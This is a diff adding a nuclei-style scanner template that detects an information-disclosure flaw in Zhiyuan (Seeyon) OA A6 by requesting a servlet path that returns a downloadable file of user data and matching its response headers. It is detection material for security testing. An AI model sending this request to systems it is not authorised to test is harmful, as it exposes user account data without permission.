@@ -1,0 +1,32 @@
+id: zhiyuan-oa-info-leak
+name: Zhiyuan Oa A6-s info Leak
+author: pikpikcu
+severity: info
+tags:
+- zhiyuan
+- leak
+- disclosure
+- seeyon
+- vuln
+- nuclei
+references:
+- https://github.com/apachecn/sec-wiki/blob/c73367f88026f165b02a1116fe1f1cd2b8e8ac37/doc/unclassified/zhfly3351.md
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /yyoa/DownExcelBeanServlet?contenttype=username&contentvalue=&state=1&per_id=0
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    part: header
+    words:
+    - attachment
+    - application/x-msdownload
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
